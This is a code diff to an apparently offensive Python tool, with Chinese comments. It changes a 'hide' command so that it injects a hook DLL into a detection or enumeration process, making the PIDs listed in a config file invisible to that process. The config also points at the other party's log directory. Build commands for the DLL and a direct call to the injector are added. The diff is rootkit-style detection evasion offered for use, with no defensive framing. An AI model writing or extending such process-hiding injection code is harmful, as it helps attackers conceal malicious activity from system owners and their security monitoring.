@@ -222,15 +222,34 @@ def cmd_clear():
 
 
 def cmd_hide(pid):
+    """把 evasion_hook.dll 注入到「枚举方/检测方」进程，使其看不见 evasion_hook.ini 里配的目标 PID。
+
+    注意 pid 参数语义：这是**被注入的检测方进程 PID**，
+    而要隐藏的 PID 列表写在 evasion_hook.ini 的 [cfg] pids= 里。
+    """
     here = os.path.dirname(os.path.abspath(__file__))
     hook_dll = os.path.join(here, "evasion_hook.dll")
-    injector = os.path.join(here, "inject_shield.py")
     if not os.path.exists(hook_dll):
         print("[evasion] 缺 evasion_hook.dll（先编译 evasion_hook.c，见 README）")
-        print(f"  编译命令: cl /LD /O2 evasion_hook.c /link advapi32.lib user32.lib")
+        print(f"  编译命令: cl /LD /O2 evasion_hook.c /link advapi32.lib user32.lib kernel32.lib")
+        print(f"  或 MinGW: gcc -shared -O2 evasion_hook.c -o evasion_hook.dll "
+              f"-ladvapi32 -luser32 -lkernel32")
         return
-    print(f"[evasion] 用 hook DLL 隐藏 PID={pid}（注入到枚举方进程）")
-    print(f"  手动: python inject_shield.py --dll \"{hook_dll}\" --target-pid {pid}")
+    ini = os.path.join(here, "evasion_hook.ini")
+    if not os.path.exists(ini):
+        print(f"[evasion] 缺 evasion_hook.ini，需要先写好要隐藏的 PID 列表，例如：")
+        print(f"  [cfg]")
+        print(f"  pids=1234,5678")
+        print(f"  logdir=C:\\path\\to\\对方日志目录")
+        return
+    print(f"[evasion] 把 {os.path.basename(hook_dll)} 注入检测方进程 PID={pid}")
+    try:
+        import inject_shield
+    except Exception as e:
+        print(f"[evasion] 无法加载 inject_shield: {e}")
+        return
+    ok = inject_shield.inject_dll(pid, hook_dll)
+    print(f"[evasion] 注入{'成功' if ok else '失败'}")
 
 
 def main():
